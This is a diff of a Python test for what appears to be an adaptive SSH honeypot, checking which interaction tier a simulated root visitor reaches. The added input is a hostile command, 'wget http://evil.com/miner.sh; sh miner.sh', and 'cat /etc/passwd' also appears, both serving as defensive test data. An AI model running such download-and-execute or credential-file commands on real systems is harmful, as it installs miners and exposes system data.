@@ -135,9 +135,10 @@ def test_adaptive_session_full_lifecycle_visitor_memory_persistence():
         )
         adapter1.on_kex_completed(client_version="SSH-2.0-OpenSSH_8.9", hassh="12345")
         adapter1.on_auth_completed(success=True, failed_count=5, username="root")
-        assert adapter1.current_tier == "T2"
+        assert adapter1.current_tier == "T1"
 
-        adapter1.on_command_received("uname -a")
+        adapter1.on_command_received("wget http://evil.com/miner.sh; sh miner.sh")
+        assert adapter1.current_tier == "T2"
         adapter1.on_command_received("id")
         adapter1.on_command_received("cat /etc/passwd")
 
